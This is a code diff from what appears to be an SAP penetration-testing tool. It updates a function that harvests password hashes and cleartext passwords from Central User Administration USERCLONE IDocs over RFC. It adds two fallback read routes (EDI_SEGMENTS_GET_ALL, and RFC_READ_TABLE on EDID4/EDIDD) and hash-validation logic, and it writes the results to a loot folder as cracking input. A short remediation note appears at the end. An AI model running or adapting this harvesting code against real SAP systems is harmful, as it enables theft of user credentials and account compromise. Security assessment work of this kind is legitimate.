@@ -15,17 +15,23 @@ key, SE38, or RFC_ABAP_INSTALL_AND_RUN.
 
 Two extraction routes:
 
-  * **Route A — BAPI** ``IDOC_READ_COMPLETELY``:  kernel-side segment
-    parse; needs ``S_RFC`` on function group ``EDI1``.  Preferred
-    because the kernel hands back typed segments and bypasses the
-    ``RFC_READ_TABLE`` 512-byte WA truncation.
+  * **Route A — RFC** ``EDI_SEGMENTS_GET_ALL`` (function group
+    SAPLEDI1).  One call per DOCNUM: the kernel hands back the full
+    segment list (``IDOC_CONTAINERS``) with SDATA, HLEVEL, PSGNUM,
+    SEGNUM.  Preferred because the kernel does the storage-schema
+    lookup for us (the data lives in EDIDD on 4.6x, EDID4 on 7.x+,
+    …) and because the auth boundary is ``S_RFC`` on SAPLEDI1 —
+    different from Route B's ``S_TABU_NAM``.  Note: the historical
+    ``IDOC_READ_COMPLETELY`` is no longer RFC-remote — SAP cleared
+    the flag — so this module avoids it.
 
-  * **Route B — ``RFC_READ_TABLE`` with SDATA-offset slicing**:  used
-    when the BAPI is denied.  Needs ``S_TABU_NAM`` / ``S_TABU_DIS``
-    (auth-group ``EC``) on EDIDC/EDIDD.  The FIELDS parameter can
-    request slices of a single column via ``{FIELDNAME, OFFSET,
-    LENGTH}``, which sidesteps the WA-width cap just like
-    ``sap_oa2c.py`` does for OA2P_SCOPES.
+  * **Route B — direct** ``RFC_READ_TABLE`` on the IDoc data table:
+    EDID4 on NetWeaver 7.0+, EDIDD on 4.6x and earlier (we probe
+    once and pick the readable one).  SDATA is returned via
+    ``USE_ET_DATA_4_RETURN='X'`` to bypass the 512-byte WA cap, and
+    offsets are parsed client-side.  Used when Route A is denied by
+    ``S_RFC`` on SAPLEDI1.  Needs ``S_TABU_NAM`` / ``S_TABU_DIS``
+    (auth-group ``EC``) on EDID4 / EDIDD.
 
 The parser is release-aware: on modern CODVN=H kernels the BCODE +
 PASSCODE fields may be left blank (the master only populates
@@ -245,135 +251,232 @@ def _enumerate_userclone_idocs(node: SAPNode, creds: Credentials,
 
 
 # ---------------------------------------------------------------------------
-# Segment-by-segment extraction — Route B (RFC_READ_TABLE EDIDD)
+# Segment-by-segment extraction — Route B (RFC_READ_TABLE on IDoc data)
+#
+# The IDoc data table has moved around across SAP releases:
+#   * 4.0 – 4.6B/C :  EDIDD — transparent, readable via RFC_READ_TABLE.
+#   * 7.0+        :  EDIDD becomes a DDIC structure; actual rows live
+#                     in release-aware ``EDID4`` (transparent table with
+#                     the same columns + one extra COUNTR for sequence).
+# On a 7.x+ kernel RFC_READ_TABLE on ``EDIDD`` returns the DA/300
+# ``TABLE_NOT_AVAILABLE`` ABAP application error — seen live on SB2
+# (kernel 793).  We detect which table the release exposes on a single
+# sample DOCNUM and use the winner for every batch.
 # ---------------------------------------------------------------------------
 
-def _read_edidd_segments_for(node: SAPNode, creds: Credentials,
-                              docnums: list, segnam: str,
-                              sdata_slices: list) -> list:
-    """Read ``EDIDD`` rows restricted to one segment type across a batch
-    of DOCNUMs.  ``sdata_slices`` is a list of (field_name, offset,
-    length) tuples — each becomes an SDATA-offset slice in the FIELDS
-    parameter so the kernel hands us only the bytes we want.
+_IDOC_DATA_TABLE_CANDIDATES = ("EDID4", "EDIDD")
 
-    Returns rows keyed by the slice names plus DOCNUM, SEGNUM, PSGNUM,
-    HLEVEL so segments can be joined back to their IDoc + parent-segment
-    tree.
+
+def _detect_idoc_data_table(node: SAPNode, creds: Credentials,
+                              sample_docnum: str) -> Optional[str]:
+    """Return the first readable IDoc-data table name, or ``None``
+    when neither exists on this release.
+
+    Bypasses ``read_table`` so a ``TABLE_NOT_AVAILABLE`` ABAP
+    exception on a release-wrong candidate surfaces here instead of
+    being swallowed.  A successful call with 0 rows still counts as
+    "exists" — what we need is that the kernel accepts the table
+    name.
     """
     from sapmap_rfc import _get_connection
+    # Move to the next candidate on ANY exception, not only on
+    # TABLE_NOT_AVAILABLE.  A role that grants S_TABU_NAM on EDIDD
+    # only (legacy roles that pre-date the 7.x EDID4 split) raises
+    # AUTHORIZATION_FAILED on EDID4; if we return EDID4 anyway we
+    # never try EDIDD and silently miss every harvestable hash.  Only
+    # a SUCCESSFUL probe returns a table name; if every candidate
+    # fails, return None and let the caller surface it.
     try:
-        from pyrfc import ABAPApplicationError  # type: ignore
-    except Exception:  # pragma: no cover
-        ABAPApplicationError = Exception  # type: ignore
+        with _get_connection(node, creds) as conn:
+            for table in _IDOC_DATA_TABLE_CANDIDATES:
+                try:
+                    conn.call(
+                        "RFC_READ_TABLE",
+                        QUERY_TABLE=table,
+                        DELIMITER="|",
+                        ROWCOUNT=1,
+                        FIELDS=[{"FIELDNAME": "DOCNUM"}],
+                        OPTIONS=[{"TEXT":
+                                   f"DOCNUM = '{sample_docnum}'"}],
+                    )
+                    return table
+                except Exception as e:
+                    logger.debug(f"{table}@{node.sid} probe: {e}")
+                    continue
+    except Exception as e:
+        logger.debug(f"_get_connection@{node.sid} probe failed: {e}")
+    return None
+
+
+def _read_idoc_segments_table(node: SAPNode, creds: Credentials,
+                                docnums: list, segnam: str, table: str,
+                                on_error: Optional[Callable[[str], None]]
+                                = None) -> list:
+    """Read IDoc-data rows for one segment type across a batch of
+    DOCNUMs from ``table`` (``EDID4`` or ``EDIDD``).  Returns rows
+    with full ``SDATA`` so the caller can parse offsets client-side.
+
+    ``on_error`` is invoked with the first per-batch error message so
+    denials and transport failures aren't swallowed silently.
+
+    The ``long_strings=True`` / ET_DATA path lifts the 512-byte WA
+    cap so the full CHAR(1000) ``SDATA`` comes back intact on kernels
+    that honour the flag; kernels that don't fall through to ``DATA``
+    with WA truncation, which still carries bytes 0..~500 — enough
+    for our deepest needed offset (``CODVS`` at 366+1).
+    """
+    from sapmap_rfc import read_table
 
     out: list = []
     if not docnums:
         return out
 
-    # Build a FIELDS table.  RFC_READ_TABLE accepts offset slicing when
-    # OFFSET+LENGTH are passed alongside FIELDNAME on the same table
-    # row — the kernel returns just that byte range in the WA.
-    fields = [
-        {"FIELDNAME": "DOCNUM"},
-        {"FIELDNAME": "SEGNUM"},
-        {"FIELDNAME": "PSGNUM"},
-        {"FIELDNAME": "HLEVEL"},
-    ]
-    for name, offset, length in sdata_slices:
-        fields.append({"FIELDNAME": "SDATA",
-                       "OFFSET": str(offset),
-                       "LENGTH": str(length)})
-
-    # EDIDD SEGNAM filter — pass on each page because a batched IN(...)
-    # clause on DOCNUM can exceed the OPTIONS 72-char line width; we
-    # chunk by DOCNUM instead.
+    reported_error = False
     CHUNK = 50
     for i in range(0, len(docnums), CHUNK):
         batch = docnums[i:i + CHUNK]
-        in_list = ",".join(f"'{d}'" for d in batch)
-        where = f"SEGNAM = '{segnam}' AND DOCNUM IN ({in_list})"
+        # IMPORTANT: build the IN-list with whitespace between tokens
+        # so read_table's 72-char OPTIONS splitter can find safe
+        # break points.  Without this, a comma-only join produces a
+        # long whitespace-free run; the splitter falls back to a
+        # hard-cut at byte 72 which lands INSIDE a quoted DOCNUM
+        # literal.  SAP's kernel then concatenates the OPTIONS rows
+        # with a single-space separator (documented behaviour that
+        # read_table's AGR_1251 fix was written to exploit), yielding
+        # a malformed WHERE and raising OPTION_NOT_VALID.  Spaces
+        # around every comma give the splitter a break point every
+        # ~20 chars and keep every token whole across row boundaries.
+        in_list = " , ".join(f"'{d}'" for d in batch)
+        where = f"SEGNAM = '{segnam}' AND DOCNUM IN ( {in_list} )"
         try:
-            with _get_connection(node, creds) as conn:
-                params = {
-                    "QUERY_TABLE": "EDIDD",
-                    "DELIMITER": "|",
-                    "ROWCOUNT": 0,
-                    "FIELDS": fields,
-                }
-                # Reuse read_table's OPTIONS-splitter for the WHERE.
-                options = []
-                _rest = where
-                while _rest:
-                    if len(_rest) <= 72:
-                        options.append({"TEXT": _rest})
-                        break
-                    split_at = _rest.rfind(" ", 0, 72)
-                    if split_at <= 0:
-                        split_at = 72
-                    options.append({"TEXT": _rest[:split_at]})
-                    _rest = _rest[split_at:].lstrip()
-                params["OPTIONS"] = options
-
-                result = conn.call("RFC_READ_TABLE", **params)
-        except Exception as e:  # ABAP or transport error
-            logger.debug(f"EDIDD slice on {node.sid} segment={segnam} "
+            rows = read_table(
+                node, table,
+                fields=["DOCNUM", "SEGNUM", "PSGNUM", "HLEVEL", "SDATA"],
+                where=where,
+                max_rows=len(batch) * 50,  # ~50 segs per IDoc upper bound
+                creds=creds,
+                long_strings=True,
+                quiet=True,
+            )
+            out.extend(rows or [])
+        except Exception as e:
+            logger.debug(f"{table} read on {node.sid} segment={segnam} "
                          f"chunk={i}: {e}")
+            if on_error and not reported_error:
+                try:
+                    on_error(str(e))
+                except Exception:
+                    pass
+                reported_error = True
             continue
-
-        field_meta = result.get("FIELDS") or []
-        # Rebuild the column ordering the kernel used so we can parse
-        # the WA.  For slice rows FIELDNAME is still "SDATA" in the
-        # metadata — correlate by OFFSET to our slice names.
-        column_order: list = []
-        slice_by_offset = {str(o): nm for nm, o, _ in sdata_slices}
-        for fm in field_meta:
-            fname = (fm.get("FIELDNAME") or "").strip()
-            if fname == "SDATA":
-                col = slice_by_offset.get(
-                    str(fm.get("OFFSET") or "").lstrip("0") or "0",
-                    None)
-                if col is None:
-                    col = slice_by_offset.get(
-                        str(fm.get("OFFSET") or ""), "SDATA")
-                column_order.append(col)
-            else:
-                column_order.append(fname)
-
-        data = result.get("DATA") or []
-        for row in data:
-            wa = (row.get("WA") or row.get("LINE") or "").rstrip("\n")
-            parts = wa.split("|")
-            row_dict = {}
-            for j, col in enumerate(column_order):
-                row_dict[col] = (parts[j].strip()
-                                 if j < len(parts) else "")
-            out.append(row_dict)
 
     return out
 
 
+def _probe_idoc_segment_names(node: SAPNode, creds: Credentials,
+                               docnum: str, table: str) -> list:
+    """Return the distinct ``SEGNAM`` values present on one IDoc,
+    read from ``table`` (``EDID4`` or ``EDIDD``).
+
+    Called for diagnostics when the E1BPLOGOND harvest returns zero
+    rows despite USERCLONE IDocs being enumerated: the operator sees
+    exactly which segments the kernel reports so they can tell a
+    schema variant apart from an auth denial or a parser bug.  On
+    error returns an empty list — the caller's own ``on_error`` on
+    the main read already explained the denial.
+    """
+    from sapmap_rfc import read_table
+    try:
+        rows = read_table(
+            node, table,
+            fields=["SEGNAM"],
+            where=f"DOCNUM = '{docnum}'",
+            max_rows=200,
+            creds=creds,
+            quiet=True,
+        )
+        names = sorted({(r.get("SEGNAM") or "").strip()
+                        for r in (rows or [])})
+        return [n for n in names if n]
+    except Exception:
+        return []
+
+
 # ---------------------------------------------------------------------------
-# Segment-by-segment extraction — Route A (BAPI IDOC_READ_COMPLETELY)
+# Segment-by-segment extraction — Route A (RFC-remote EDI_SEGMENTS_GET_ALL)
+#
+# Historically this module called ``IDOC_READ_COMPLETELY``, but SAP has
+# since cleared that FM's "remote-callable" flag — every NetWeaver
+# kernel we've probed returns ``CALL_FUNCTION_NOT_REMOTE`` and the only
+# way to execute it is from an SE37 debug session.  The remote-callable
+# replacement is ``EDI_SEGMENTS_GET_ALL`` (function group SAPLEDI1):
+# one RFC call, DOCNUM in, segment list with full SDATA out — it is the
+# same primitive WE19 / BD87 use internally.  Auth boundary: ``S_RFC``
+# on ``SAPLEDI1`` (not ``S_TABU_NAM``, which Route B needs instead).
 # ---------------------------------------------------------------------------
 
 def _read_idoc_segments_via_bapi(node: SAPNode, creds: Credentials,
-                                   docnum: str) -> list:
-    """Call ``IDOC_READ_COMPLETELY`` on one DOCNUM.  Returns the
-    ``IDOC_DATA`` list as-is — each row is a dict with SEGNAM, SDATA,
-    HLEVEL, PSGNUM etc. keys the kernel fills in.
+                                   docnum: str,
+                                   conn: object = None) -> list:
+    """Call the ``EDI_DOCUMENT_OPEN_FOR_READ`` →
+    ``EDI_SEGMENTS_GET_ALL`` → ``EDI_DOCUMENT_CLOSE_READ`` chain on one
+    DOCNUM.  Returns the ``IDOC_CONTAINERS`` list as-is — each row is
+    a dict with SEGNAM, SDATA, HLEVEL, PSGNUM, SEGNUM etc. keys the
+    kernel fills in.
+
+    OPEN is mandatory before SEGMENTS_GET_ALL: without it the kernel
+    returns ``DOCUMENT_NUMBER_INVALID`` because the IDoc isn't loaded
+    into the work-process read context yet.  CLOSE releases the
+    read-lock afterwards.  This is the WE19 / BD87 internal pattern.
+
+    Function-module name is intentionally kept opaque to the caller
+    (the helper is named ``_bapi`` from the historical BAPI path);
+    switching the FM only affected this helper.
+
+    Pass ``conn`` to reuse an open connection — the OPEN state is
+    scoped to a single conversation, so the whole chain MUST execute
+    on the same handle.  Omitting ``conn`` opens a fresh connection
+    per call, which is fine for one-off reads but slow when iterating
+    thousands of IDocs.
 
     Returns an empty list on BAPI deny / transport error; caller
     switches to Route B when every DOCNUM in a sample returns empty.
     """
     from sapmap_rfc import _get_connection
+
+    def _chain(c) -> list:
+        try:
+            c.call("EDI_DOCUMENT_OPEN_FOR_READ",
+                    DOCUMENT_NUMBER=str(docnum))
+        except Exception as e:
+            logger.debug(f"EDI_DOCUMENT_OPEN_FOR_READ on {node.sid} "
+                         f"DOCNUM={docnum}: {e}")
+            return []
+        try:
+            r = c.call("EDI_SEGMENTS_GET_ALL",
+                        DOCUMENT_NUMBER=str(docnum))
+            segs = list(r.get("IDOC_CONTAINERS") or [])
+        except Exception as e:
+            logger.debug(f"EDI_SEGMENTS_GET_ALL on {node.sid} "
+                         f"DOCNUM={docnum}: {e}")
+            segs = []
+        try:
+            c.call("EDI_DOCUMENT_CLOSE_READ",
+                    DOCUMENT_NUMBER=str(docnum))
+        except Exception as e:
+            # CLOSE failure is non-fatal — the ABAP WP will release
+            # the lock at conversation end anyway; log and continue.
+            logger.debug(f"EDI_DOCUMENT_CLOSE_READ on {node.sid} "
+                         f"DOCNUM={docnum}: {e}")
+        return segs
+
+    if conn is not None:
+        return _chain(conn)
     try:
-        with _get_connection(node, creds) as conn:
-            result = conn.call("IDOC_READ_COMPLETELY",
-                                DOCUMENT_NUMBER=str(docnum))
-            return list(result.get("IDOC_DATA") or [])
+        with _get_connection(node, creds) as c:
+            return _chain(c)
     except Exception as e:
-        logger.debug(f"IDOC_READ_COMPLETELY on {node.sid} "
-                     f"DOCNUM={docnum}: {e}")
+        logger.debug(f"BAPI chain on {node.sid} DOCNUM={docnum}: {e}")
         return []
 
 
@@ -404,12 +507,31 @@ def _parse_e1bplogond(sdata: str) -> dict:
     pwdsalted = _slice(sdata, *layout["PWDSALTEDHASH"])
     codvs = _slice(sdata, *layout["CODVS"])
 
+    # Width validation.  Without it, a kernel that returns a
+    # truncated SDATA (short WA, missing ET_DATA) hands us partial
+    # bytes — e.g. BCODE[53:60] when the WA cap landed at 60 — and
+    # the partial would otherwise pass `bcode != _BCODE_EMPTY` and
+    # land in the JTR file as a bogus 7-char hex record.
+    #
+    # BCODE is exactly 16 hex chars, PASSCODE is exactly 40 hex
+    # chars.  PWDSALTEDHASH must have a complete tag — "{x-is...}" —
+    # with content between {x-is and } (the version identifier) AND
+    # at least one non-space char after } (the base64 digest + salt).
+    # A truncation that lands before the closing } produces a
+    # tag-only prefix we reject outright.
+    bcode_valid = (len(bcode) == 16 and bcode != _BCODE_EMPTY)
+    passcode_valid = (len(passcode) == 40 and set(passcode) != {"0"})
+    pwdsalted_valid = False
+    if pwdsalted.startswith("{x-is") and "}" in pwdsalted:
+        close = pwdsalted.index("}")
+        if close >= 5 and pwdsalted[close + 1:].strip():
+            pwdsalted_valid = True
     return {
-        "bcode":          bcode if bcode and bcode != _BCODE_EMPTY else "",
+        "bcode":          bcode if bcode_valid else "",
         "codvn":          codvn,
-        "passcode":       passcode if passcode and set(passcode) != {"0"} else "",
+        "passcode":       passcode if passcode_valid else "",
         "codvc":          codvc,
-        "pwdsaltedhash":  pwdsalted if pwdsalted.startswith("{x-is") else "",
+        "pwdsaltedhash":  pwdsalted if pwdsalted_valid else "",
         "codvs":          codvs,
     }
 
@@ -473,6 +595,14 @@ def harvest_cua_hashes(node: SAPNode,
                             "to read EDIDC/EDIDD")
         return result
 
+    # max_idocs=0 means "no limit" in RFC_READ_TABLE — the OPPOSITE
+    # of what a caller expecting a safe dry-run would want.  Treat
+    # non-positive values as an operator error and bail cleanly.
+    if max_idocs <= 0:
+        result["error"] = (f"invalid max_idocs={max_idocs} "
+                            f"(must be a positive integer)")
+        return result
+
     # ---- role ----
     _log(f"[*] {node.sid}: Probing CUA role (USZBVSYS / EDIDC "
          f"MESTYP='USERCLONE')...")
@@ -503,122 +633,217 @@ def harvest_cua_hashes(node: SAPNode,
     _log(f"[+] {node.sid}: {len(idocs)} USERCLONE IDocs found")
 
     docnums = [i["DOCNUM"] for i in idocs if i.get("DOCNUM")]
+    if not docnums:
+        _log(f"[-] {node.sid}: EDIDC returned {len(idocs)} row(s) "
+             f"but none carry a DOCNUM — kernel/parser shape "
+             f"mismatch.  Nothing to harvest.")
+        result["ok"] = True
+        return result
 
-    # ---- extract segments: try BAPI first ----
-    # We attempt the BAPI on a small sample first; if every call returns
-    # empty, fall back to EDIDD table reads.
+    # ---- extract segments: try BAPI first, then direct-table ----
+    # Route A — RFC-remote ``EDI_SEGMENTS_GET_ALL`` (function group
+    # SAPLEDI1).  This is the same primitive WE19/BD87 use internally,
+    # and it is RFC-enabled on every NetWeaver kernel we have probed.
+    # Auth boundary: ``S_RFC`` on ``SAPLEDI1``.
+    # Route B (fallback) — direct RFC_READ_TABLE on EDID4 / EDIDD.
+    # Auth boundary: ``S_TABU_NAM`` on auth-group ``EC``.
+    # IDOC_READ_COMPLETELY, the historical BAPI, is no longer
+    # RFC-remote (SAP cleared the flag), which is why Route A used to
+    # fall back to Route B on any 7.x+ kernel.
+    # Route A — one open connection, replayed OPEN/READ/CLOSE chain
+    # for each DOCNUM.  SAPLEDI1's OPEN state is per-conversation, so
+    # the whole chain must share the same handle; opening a fresh
+    # connection per IDoc also makes the sample rate O(network RTT).
+    from sapmap_rfc import _get_connection
+
+    def _walk_bapi_segments(segs: list, dn: str) -> list:
+        """Convert a BAPI segment list to USERCLONE records.  Walks
+        in document order: each E1BPBNAME starts a new user record,
+        subsequent METHOD / LOGOND attach to the current one.
+        Handles both nested (parent-child) and flat (all HLEVEL=01
+        siblings) CUA USERCLONE layouts."""
+        recs = []
+        current = None
+        for seg in segs:
+            nm = (seg.get("SEGNAM") or "").strip()
+            sdata = seg.get("SDATA") or ""
+            if nm == "E1BPBNAME":
+                if current:
+                    recs.append(current)
+                current = {
+                    "docnum": str(dn),
+                    "username": _parse_e1bpbname(sdata),
+                    "method": "",
+                    "hashes": {},
+                    "cleartext": "",
+                }
+            elif current is not None and nm == "E1BPMETHOD":
+                current["method"] = _parse_e1bpmethod(sdata)
+            elif current is not None and nm == "E1BPLOGOND":
+                current["hashes"] = _parse_e1bplogond(sdata)
+            elif (current is not None
+                  and nm in ("E1XPASSWORD", "E1BPPWD")):
+                current["cleartext"] = _slice(sdata, 0, 40)
+        if current:
+            recs.append(current)
+        return recs
+
     use_bapi = False
-    if prefer_bapi:
-        sample = docnums[: min(3, len(docnums))]
-        bapi_rows = 0
-        for dn in sample:
-            segs = _read_idoc_segments_via_bapi(node, creds, dn)
-            if segs:
-                bapi_rows += len(segs)
-        use_bapi = bapi_rows > 0
-        _log(f"[*] {node.sid}: BAPI probe — "
-             f"{'OK' if use_bapi else 'denied, falling back to EDIDD'}")
-
-    # per-DOCNUM dicts of segments, each segment a dict of parsed fields
+    # Table the direct-table read actually used (EDID4, EDIDD, or
+    # empty when Route A served the harvest).  Threaded into the
+    # sidecar's "source" field so forensic audits see the real
+    # primitive, not the historical FM name.
+    data_table_used = ""
     userclone_records: list = []
 
-    if use_bapi:
+    if prefer_bapi:
+        # Try to collect all IDoc segments via Route A on a single
+        # shared connection.  If the first 3 samples all return 0
+        # segments, we treat the BAPI as denied and fall back to
+        # Route B direct-table reads.
+        bapi_segments_by_dn: dict = {}
+        bapi_probe_hits = 0
+        try:
+            with _get_connection(node, creds) as conn:
+                probe = docnums[: min(3, len(docnums))]
+                for dn in probe:
+                    segs = _read_idoc_segments_via_bapi(
+                        node, creds, dn, conn=conn)
+                    bapi_segments_by_dn[dn] = segs
+                    if segs:
+                        bapi_probe_hits += 1
+                if bapi_probe_hits > 0:
+                    use_bapi = True
+                    _log(f"[*] {node.sid}: BAPI probe — "
+                         f"EDI_SEGMENTS_GET_ALL OK")
+                    # Continue harvesting the rest on this handle.
+                    # Track consecutive-empty runs so that a dead /
+                    # dropped conversation (gateway restart, NI
+                    # timeout, keepalive miss) doesn't silently lose
+                    # the tail of the DOCNUM list.  If we see many
+                    # consecutive empties after the probe succeeded,
+                    # log a diagnostic naming the stall point.
+                    consec_empty = 0
+                    stall_warned = False
+                    STALL_THRESHOLD = 20
+                    for dn in docnums:
+                        if dn in bapi_segments_by_dn:
+                            segs = bapi_segments_by_dn[dn]
+                        else:
+                            segs = _read_idoc_segments_via_bapi(
+                                node, creds, dn, conn=conn)
+                        if segs:
+                            consec_empty = 0
+                        else:
+                            consec_empty += 1
+                            if (consec_empty >= STALL_THRESHOLD
+                                and not stall_warned):
+                                _log(f"[-] {node.sid}: BAPI chain "
+                                     f"returned empty on "
+                                     f"{consec_empty} consecutive "
+                                     f"DOCNUMs starting at {dn} — "
+                                     f"likely dropped conversation; "
+                                     f"tail may be incomplete")
+                                stall_warned = True
+                        userclone_records.extend(
+                            _walk_bapi_segments(segs, dn))
+                else:
+                    _log(f"[*] {node.sid}: BAPI probe — "
+                         f"EDI_SEGMENTS_GET_ALL empty / denied, "
+                         f"falling back to direct-table read")
+        except Exception as e:
+            logger.debug(f"BAPI pass on {node.sid}: {e}")
+            _log(f"[*] {node.sid}: BAPI probe — connection error, "
+                 f"falling back to direct-table read")
+
+    if not use_bapi:
+        # Route B — direct-table read of EDID4 (modern) / EDIDD
+        # (legacy).  One probe decides which table this kernel
+        # exposes.  Three batched SEGNAM reads collect the segments
+        # we need, each DOCNUM groups them into one USERCLONE record.
+        sample_dn = docnums[0]
+        data_table = _detect_idoc_data_table(node, creds, sample_dn)
+        if data_table is None:
+            _log(f"[-] {node.sid}: Neither EDID4 nor EDIDD is readable "
+                 f"on this release — check S_TABU_NAM on auth-group "
+                 f"'EC' for the current RFC user.")
+            data_table = "EDID4"  # try anyway; errors will surface
+        else:
+            _log(f"[*] {node.sid}: Using {data_table} for IDoc segment "
+                 f"reads")
+        data_table_used = data_table
+
+        route_b_errors: list = []
+
+        def _collect_err(msg: str) -> None:
+            route_b_errors.append(msg)
+
+        # Read each segment type we care about, including the two
+        # cleartext-password extension segments so Route B surfaces
+        # the HIGH-severity finding that Route A surfaces.
+        route_b_segnams = ["E1BPBNAME", "E1BPMETHOD", "E1BPLOGOND",
+                            "E1XPASSWORD", "E1BPPWD"]
+        all_rows: list = []
+        for segnam in route_b_segnams:
+            rows = _read_idoc_segments_table(
+                node, creds, docnums, segnam, data_table,
+                on_error=_collect_err)
+            # Tag each row with its segnam so the merged walk can
+            # dispatch on it without re-matching SEGNAM strings.
+            for r in rows or []:
+                r["_segnam"] = segnam
+            all_rows.extend(rows or [])
+
+        if route_b_errors:
+            _log(f"[-] {node.sid}: {data_table} read error (first of "
+                 f"{len(route_b_errors)}): "
+                 f"{route_b_errors[0][:200]}")
+
+        # Diagnostic: if we have IDocs but zero E1BPLOGOND rows came
+        # back, list the segments the sample IDoc actually carries so
+        # the operator can tell a schema variant / segment-rename
+        # apart from an auth denial or a parser issue.
+        logond_count = sum(1 for r in all_rows
+                           if r.get("_segnam") == "E1BPLOGOND")
+        if logond_count == 0 and docnums:
+            seg_names = _probe_idoc_segment_names(
+                node, creds, sample_dn, data_table)
+            if seg_names:
+                _log(f"[-] {node.sid}: No E1BPLOGOND rows harvested; "
+                     f"IDoc {sample_dn} carries segments: "
+                     f"{', '.join(seg_names)}")
+            else:
+                _log(f"[-] {node.sid}: No E1BPLOGOND rows harvested "
+                     f"and {data_table} probe on IDoc {sample_dn} "
+                     f"returned 0 rows — likely S_TABU_NAM / "
+                     f"S_TABU_DIS denied on {data_table} "
+                     f"(auth-group 'EC').")
+
+        # Group every segment by DOCNUM and sort by SEGNUM so the
+        # SAME in-document walker Route A uses can run over these
+        # rows.  That gives Route A / Route B parity on: (i) flat
+        # sibling vs nested CUA USERCLONE layouts, (ii) pack-mode
+        # IDocs with N > 1 users (N records emitted), (iii) multiple
+        # E1BPLOGOND per user (last-wins, matching Route A's plain
+        # overwrite), (iv) E1XPASSWORD / E1BPPWD cleartext capture.
+        by_dn: dict = {}
+        for r in all_rows:
+            by_dn.setdefault(r.get("DOCNUM", ""), []).append(r)
+        for v in by_dn.values():
+            v.sort(key=lambda r: (r.get("SEGNUM") or ""))
+
         for dn in docnums:
-            segs = _read_idoc_segments_via_bapi(node, creds, dn)
-            # Group segments by HLEVEL/PSGNUM so BNAME + METHOD +
-            # LOGOND belonging to the same user come together.  CUA
-            # USERCLONE02 structure: parent E1BPBNAME at HLEVEL=1 with
-            # child E1BPMETHOD, E1BPLOGOND, ... at HLEVEL=2 under it.
-            current = None
-            for seg in segs:
-                nm = (seg.get("SEGNAM") or "").strip()
-                sdata = seg.get("SDATA") or ""
-                if nm == "E1BPBNAME":
-                    if current:
-                        userclone_records.append(current)
-                    current = {
-                        "docnum": str(dn),
-                        "username": _parse_e1bpbname(sdata),
-                        "method": "",
-                        "hashes": {},
-                        "cleartext": "",
-                    }
-                elif current is not None and nm == "E1BPMETHOD":
-                    current["method"] = _parse_e1bpmethod(sdata)
-                elif current is not None and nm == "E1BPLOGOND":
-                    current["hashes"] = _parse_e1bplogond(sdata)
-                elif (current is not None
-                      and nm in ("E1XPASSWORD", "E1BPPWD")):
-                    # CUA extensions occasionally carry a cleartext
-                    # password in the first ~40 bytes of SDATA — rare,
-                    # but worth catching when present.
-                    current["cleartext"] = _slice(sdata, 0, 40)
-            if current:
-                userclone_records.append(current)
-    else:
-        # Route B — three separate table reads keyed by (DOCNUM,
-        # HLEVEL, PSGNUM).  Newer kernels guarantee SEGNUM ordering
-        # matches the physical IDoc layout.
-        bname_rows = _read_edidd_segments_for(
-            node, creds, docnums, "E1BPBNAME",
-            [("BNAME", 0, 12)])
-        method_rows = _read_edidd_segments_for(
-            node, creds, docnums, "E1BPMETHOD",
-            [("METHOD", 0, 32)])
-        logond_rows = _read_edidd_segments_for(
-            node, creds, docnums, "E1BPLOGOND",
-            [("BCODE",         53,  16),
-             ("CODVN",         69,  1),
-             ("PASSCODE",      70,  40),
-             ("CODVC",         110, 1),
-             ("PWDSALTEDHASH", 111, 255),
-             ("CODVS",         366, 1)])
-
-        # Index by (DOCNUM, HLEVEL, PSGNUM) — the parent BNAME segment's
-        # SEGNUM is the PSGNUM of each child.  method_rows + logond_rows
-        # share the parent BNAME's SEGNUM via PSGNUM.
-        bname_by_parent = {}
-        for r in bname_rows:
-            key = (r.get("DOCNUM"), r.get("SEGNUM"))
-            bname_by_parent[key] = r.get("BNAME", "").strip()
-
-        def _logond_to_hashes(r):
-            # Drop zero sentinels + non-tagged pwdsaltedhash just like
-            # _parse_e1bplogond.
-            bcode = r.get("BCODE", "")
-            passcode = r.get("PASSCODE", "")
-            pwdsalted = r.get("PWDSALTEDHASH", "")
-            return {
-                "bcode":         (bcode
-                                   if bcode and bcode != _BCODE_EMPTY
-                                   else ""),
-                "codvn":         r.get("CODVN", ""),
-                "passcode":      (passcode
-                                   if passcode and set(passcode) != {"0"}
-                                   else ""),
-                "codvc":         r.get("CODVC", ""),
-                "pwdsaltedhash": (pwdsalted
-                                   if pwdsalted.startswith("{x-is")
-                                   else ""),
-                "codvs":         r.get("CODVS", ""),
-            }
-
-        method_by_parent = {}
-        for r in method_rows:
-            key = (r.get("DOCNUM"), r.get("PSGNUM"))
-            method_by_parent[key] = r.get("METHOD", "").strip().upper()
-
-        for r in logond_rows:
-            parent_key = (r.get("DOCNUM"), r.get("PSGNUM"))
-            username = bname_by_parent.get(parent_key, "")
-            method = method_by_parent.get(parent_key, "")
-            userclone_records.append({
-                "docnum":    r.get("DOCNUM", ""),
-                "username":  username,
-                "method":    method,
-                "hashes":    _logond_to_hashes(r),
-                "cleartext": "",
-            })
+            segs = by_dn.get(dn, [])
+            if not segs:
+                continue
+            # Shape each row the walker expects: a dict with SEGNAM
+            # + SDATA keys.  Route-A segment dicts carry those from
+            # EDI_SEGMENTS_GET_ALL's IDOC_CONTAINERS natively; our
+            # table rows just need the alias.
+            shaped = [{"SEGNAM": r.get("_segnam", ""),
+                        "SDATA": r.get("SDATA") or ""}
+                       for r in segs]
+            userclone_records.extend(_walk_bapi_segments(shaped, dn))
 
     # ---- filter + dedupe ----
     # Keep only CLONE/MODIFY verbs (or unknown — we can't be sure the
@@ -702,8 +927,8 @@ def harvest_cua_hashes(node: SAPNode,
             "idoc_num":       rec.get("docnum", ""),
             "extracted_at":   datetime.now(timezone.utc).isoformat(
                 timespec="seconds"),
-            "source":         "IDOC_READ_COMPLETELY" if use_bapi
-                              else "RFC_READ_TABLE/EDIDD",
+            "source":         ("EDI_SEGMENTS_GET_ALL" if use_bapi
+                                else f"RFC_READ_TABLE/{data_table_used}"),
         })
 
     def _pw(suffix, lines):
@@ -805,12 +1030,23 @@ def build_harvest_finding(result: dict, node: SAPNode) -> Optional[Finding]:
         severity=sev,
         description=("Password hashes replicated via Central User "
                      "Administration USERCLONE IDocs were extracted "
-                     "from EDIDC/EDIDD and written to loot/cua_hashes/."),
-        remediation=("Block RFC read access to EDIDC/EDIDD and the "
-                      "IDOC_READ_COMPLETELY BAPI for interactive users "
-                      "(S_TABU_NAM / S_RFC on EDI1).  Audit SAL for "
-                      "RFC_READ_TABLE EDIDC/EDIDD calls.  Consider "
-                      "SAP Note 2293011 / UCON for the WebSocket-RFC "
